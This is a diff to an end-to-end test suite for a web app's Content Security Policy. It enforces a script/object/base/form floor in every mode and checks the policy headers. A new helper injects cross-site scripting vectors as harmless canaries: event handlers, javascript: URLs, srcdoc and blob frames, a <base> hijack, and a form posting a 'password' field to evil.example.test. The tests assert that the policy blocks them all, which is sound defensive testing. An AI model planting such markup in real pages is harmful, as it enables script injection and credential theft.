@@ -23,6 +23,11 @@ import {
  * (`vite build` + `vite preview`): the dev server's policy is not the one that
  * ships (kit loosens style-src there for Vite's injected styles).
  *
+ * Every mode enforces the floor — what may run as code (script-src, worker-src,
+ * object-src, base-uri, form-action) — so the script, inline-markup and <base>/form
+ * checks expect the same refusals in all three, `off` (production's default) first
+ * of all. CSP_MODE phases only the rest.
+ *
  * Each mode gets its own build in its own `kit.outDir` (MOKURO_E2E_KIT_OUT_DIR,
  * under node_modules — see BUILDS), so the suite's dev server never sees its
  * generated files change. `vercel.json`'s
@@ -172,6 +177,32 @@ function stopPreview(preview: ChildProcess | null) {
   }
 }
 
+/** A policy header as directive → sources, in the header's own notation. */
+function parsePolicy(header: string | undefined): Record<string, string[]> {
+  return Object.fromEntries(
+    (header ?? '')
+      .split(';')
+      .map((part) => part.trim().split(/\s+/))
+      .filter(([name]) => name)
+      .map(([name, ...sources]) => [name, sources])
+  );
+}
+
+/** The directives enforced in every mode, as the header spells them (script-src apart: kit adds its hash). */
+const FLOOR = {
+  'worker-src': ["'self'", 'blob:', 'data:'],
+  'object-src': ["'none'"],
+  'base-uri': ["'none'"],
+  'form-action': ["'none'"]
+};
+const FLOOR_SCRIPT_SRC = [
+  "'self'",
+  "'wasm-unsafe-eval'",
+  GAPI,
+  'https://apis.google.com/_/scs/',
+  GIS
+];
+
 /** Every CSP / Permissions-Policy complaint the browser writes to the console. */
 function watchConsole(page: Page) {
   const csp: string[] = [];
@@ -243,6 +274,66 @@ async function pixel(page: Page, x: number, y: number): Promise<[number, number,
   return [raw[1], raw[2], raw[3]];
 }
 
+/** Each piece of {@link injectHostileMarkup} that would run code, by the name it leaves. */
+const CANARIES = [
+  'inline script',
+  'onerror',
+  'svg onbegin',
+  'onclick',
+  'javascript url',
+  'srcdoc script',
+  'iframe javascript url',
+  'blob document'
+];
+
+/**
+ * Put markup that tries to run code into the page through a live parser, as a
+ * sanitiser bug would, and return the canaries that ran.
+ */
+async function injectHostileMarkup(page: Page, { form = true } = {}): Promise<string[]> {
+  await page.evaluate(async (withForm) => {
+    (window as unknown as { __e2eCanary: string[] }).__e2eCanary = [];
+    // No quotes that end an attribute, no `<`: it goes into both.
+    const canary = (name: string) => `void window.top.__e2eCanary.push('${name}')`;
+
+    const inline = document.createElement('script');
+    inline.textContent = canary('inline script');
+    document.body.appendChild(inline);
+
+    const host = document.createElement('div');
+    document.body.appendChild(host);
+    host.innerHTML = `
+      <img src="data:image/png;base64,broken" onerror="${canary('onerror')}">
+      <svg><animate attributeName="x" dur="1s" onbegin="${canary('svg onbegin')}" /></svg>
+      <button id="e2e-onclick" onclick="${canary('onclick')}">x</button>
+      <a id="e2e-js-url" href="javascript:${canary('javascript url')}">x</a>
+      <iframe srcdoc="&lt;script&gt;${canary('srcdoc script')}&lt;/script&gt;"></iframe>
+      <iframe src="javascript:${canary('iframe javascript url')}"></iframe>
+      <object data="data:text/html,x" type="text/html"></object>
+      <form id="e2e-form" action="https://evil.example.test/" method="post">
+        <input name="password" value="secret">
+      </form>`;
+    document.getElementById('e2e-onclick')!.click();
+    document.getElementById('e2e-js-url')!.click();
+    if (withForm) (document.getElementById('e2e-form') as HTMLFormElement).submit();
+
+    // An HTML (or SVG) blob opened as a document runs in this origin, and
+    // inherits this page's policy.
+    const blob = document.createElement('iframe');
+    blob.src = URL.createObjectURL(
+      new Blob([`<script>${canary('blob document')}</` + 'script>'], { type: 'text/html' })
+    );
+    host.appendChild(blob);
+
+    // Last, and first in the document: only the first <base> counts.
+    const base = document.createElement('base');
+    base.href = 'https://evil.example.test/';
+    document.head.prepend(base);
+  }, form);
+  await page.waitForTimeout(1000);
+  return page.evaluate(() => (window as unknown as { __e2eCanary: string[] }).__e2eCanary);
+}
+
 for (const mode of MODES) {
   test.describe(`CSP_MODE=${mode}`, () => {
     test.describe.configure({ mode: 'serial' });
@@ -269,24 +360,52 @@ for (const mode of MODES) {
       expect(headers['reporting-endpoints']).toBeUndefined();
       expect(headers['report-to']).toBeUndefined();
 
-      if (mode === 'off') {
-        expect(enforced).toBeUndefined();
-        expect(reportOnly).toBeUndefined();
-        return;
+      // The floor is enforced whatever the mode; script-src is the known list
+      // plus kit's inline boot script, by hash — never a nonce on a cached shell.
+      const policy = parsePolicy(enforced);
+      expect(policy).toMatchObject(FLOOR);
+      const hashes = policy['script-src'].slice(FLOOR_SCRIPT_SRC.length);
+      expect(policy['script-src'].slice(0, FLOOR_SCRIPT_SRC.length)).toEqual(FLOOR_SCRIPT_SRC);
+      expect(hashes.length).toBeGreaterThan(0);
+      for (const hash of hashes) expect(hash).toMatch(/^'sha256-[A-Za-z0-9+/=]+'$/);
+
+      // The rest is what CSP_MODE phases: absent, reported, or enforced.
+      const floorNames = [...Object.keys(FLOOR), 'script-src'].sort();
+      if (mode === 'enforce') {
+        expect(Object.keys(policy)).toEqual(
+          expect.arrayContaining([
+            ...floorNames,
+            'style-src',
+            'img-src',
+            'connect-src',
+            'frame-src'
+          ])
+        );
+      } else {
+        expect(Object.keys(policy).sort()).toEqual(floorNames);
       }
-      const policy = mode === 'enforce' ? enforced : reportOnly;
-      expect(mode === 'enforce' ? reportOnly : enforced).toBeUndefined();
-      expect(policy).toBeTruthy();
-      // kit's inline boot script, by hash — never a nonce on a cached shell.
-      expect(policy).toMatch(/script-src [^;]*'sha256-[A-Za-z0-9+/=]+'/);
-      expect(policy).not.toMatch(/nonce-/);
-      expect(policy).not.toMatch(/report-uri/);
-      if (mode === 'report-only') expect(policy).toMatch(/report-to csp-noop/);
-      else expect(policy).not.toMatch(/report-to/);
+      if (mode === 'report-only') {
+        const reported = parsePolicy(reportOnly);
+        expect(reported).toMatchObject({ ...FLOOR, 'script-src': policy['script-src'] });
+        expect(Object.keys(reported)).toEqual(
+          expect.arrayContaining(['style-src', 'img-src', 'connect-src', 'frame-src'])
+        );
+        expect(reported['report-to']).toEqual(['csp-noop']);
+      } else {
+        expect(reportOnly).toBeUndefined();
+      }
+      for (const header of [enforced, reportOnly ?? '']) {
+        expect(header).not.toMatch(/nonce-|report-uri|'unsafe-eval'/);
+        expect(header).not.toMatch(/script-src [^;]*'unsafe-inline'/);
+      }
+      expect(enforced).not.toMatch(/report-to/);
       // The shell's inline scripts are kit's alone (app.html has none left).
       const html = (await response.text()).replace(/<!--[\s\S]*?-->/g, '');
       expect(html).not.toMatch(/<script\b[^>]*\bsrc=/);
       expect(html).not.toMatch(/<style\b/);
+      // Any other path answers with the same shell, under the same policy.
+      const other = await request.get(`${origin}/no/such/page`);
+      expect(parsePolicy(other.headers()['content-security-policy'])).toMatchObject(FLOOR);
     });
 
     test('boot, import, reader, OCR text, settings, night mode, cloud page: no app violations', async ({
@@ -471,19 +590,56 @@ for (const mode of MODES) {
         () => (window as unknown as { __e2eGoogle?: Record<string, boolean> }).__e2eGoogle ?? {}
       );
       const recorded = (await violations(page)).filter((v) => GADGETS.includes(v.blockedURI));
-      if (mode === 'off') {
-        expect(Object.keys(ran).sort()).toEqual([...GADGETS].sort());
-        expect(recorded).toEqual([]);
-        return;
-      }
-      // Report-only lets them run and counts them; enforce refuses them.
-      expect(Object.keys(ran).sort()).toEqual(mode === 'enforce' ? [] : [...GADGETS].sort());
-      expect(recorded.map((v) => v.blockedURI).sort()).toEqual([...GADGETS].sort());
-      for (const v of recorded) {
-        expect(v.disposition).toBe(mode === 'enforce' ? 'enforce' : 'report');
-        expect(v.directive).toBe('script-src-elem');
-      }
+      // script-src is in the floor: refused in every mode. Report-only counts each
+      // attempt a second time, against the policy it reports.
+      expect(ran).toEqual({});
+      const dispositions = mode === 'report-only' ? ['enforce', 'report'] : ['enforce'];
+      expect(recorded.map((v) => `${v.disposition} ${v.directive} ${v.blockedURI}`).sort()).toEqual(
+        dispositions.flatMap((d) => GADGETS.map((url) => `${d} script-src-elem ${url}`)).sort()
+      );
     });
+
+    // What a book, an OCR result or a catalog could smuggle past a sanitiser.
+    test('injected markup runs no script, moves no <base>, posts no form', async ({
+      context,
+      page
+    }) => {
+      await routeLikeVercel(context, origin);
+      await boot(page, origin);
+      const before = page.url();
+      expect(await injectHostileMarkup(page)).toEqual([]);
+      expect(page.url()).toBe(before);
+      expect(await page.evaluate(() => document.baseURI)).toBe(before);
+      // Refused by the policy, each kind of it, not failing for some other reason.
+      const refused = (await violations(page))
+        .filter((v) => v.disposition === 'enforce')
+        .map((v) => v.directive);
+      expect(new Set(refused)).toEqual(
+        new Set([
+          'script-src-elem',
+          'script-src-attr',
+          'object-src',
+          'base-uri',
+          'form-action',
+          // The blob: frame itself, once frame-src is enforced too.
+          ...(mode === 'enforce' ? ['frame-src'] : [])
+        ])
+      );
+    });
+
+    if (mode === 'off') {
+      test('control: the same markup is live where the policy is bypassed', async ({ browser }) => {
+        const context = await browser.newContext({ bypassCSP: true, serviceWorkers: 'block' });
+        const page = await context.newPage();
+        await routeLikeVercel(context, origin);
+        await boot(page, origin);
+        // Without the form: it would really navigate.
+        const ran = await injectHostileMarkup(page, { form: false });
+        expect([...new Set(ran)].sort()).toEqual([...CANARIES].sort());
+        expect(await page.evaluate(() => document.baseURI)).toBe('https://evil.example.test/');
+        await context.close();
+      });
+    }
 
     test('the service worker registers under the policy', async ({ browser }) => {
       const context = await browser.newContext({ serviceWorkers: 'allow' });
